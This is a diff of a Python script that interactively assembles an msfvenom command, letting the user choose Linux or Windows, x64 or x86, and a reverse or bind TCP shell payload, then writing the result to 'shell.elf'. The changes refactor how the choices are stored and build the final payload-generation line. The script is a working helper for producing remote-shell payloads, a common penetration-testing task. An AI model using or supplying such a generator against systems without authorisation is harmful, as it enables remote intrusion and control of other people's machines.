@@ -75,18 +75,18 @@ def get_ip(interface):
 
 # Step 1: Choose target operating system.
 options = ["linux", "windows"]
-choice = options[user_choice(options, "Enter your choice: ")]
-command = f'{command} {choice}/'
+choice = user_choice(options, "Enter your choice: ")
+operating_system = options[choice]
 
 # Step 2: Choose target architecture.
 options = ["x64", "x86"]
-choice = options[user_choice(options, "Enter your choice: ")]
-command = f'{command}{choice}/'
+choice = user_choice(options, "Enter your choice: ")
+architecture = options[choice]
 
 # Step 3: Choose payload type.
 options = ["shell_reverse_tcp", "shell_bind_tcp"]
-choice = options[user_choice(options, "Enter your choice: ")]
-command = f'{command}{choice}'
+choice = user_choice(options, "Enter your choice: ")
+payload = options[choice]
 
 # Step 4: Choose the local/remote port used by the payload.
 options = range(1,65535)
@@ -116,7 +116,7 @@ while True:
         print(f"Input not ok! Try entering a number from 1-{len(interfaces)}")
 
 # Build the final msfvenom command with the selected host/port and output file.
-command = f"{command} RHOST={ip} LPORT={port} -f elf > shell.elf"
+command = f"msfvenom -p {operating_system}/{architecture}/{payload} RHOST={ip} LPORT={port} -f elf > shell.elf"
 
 print("Generating shell...")
 
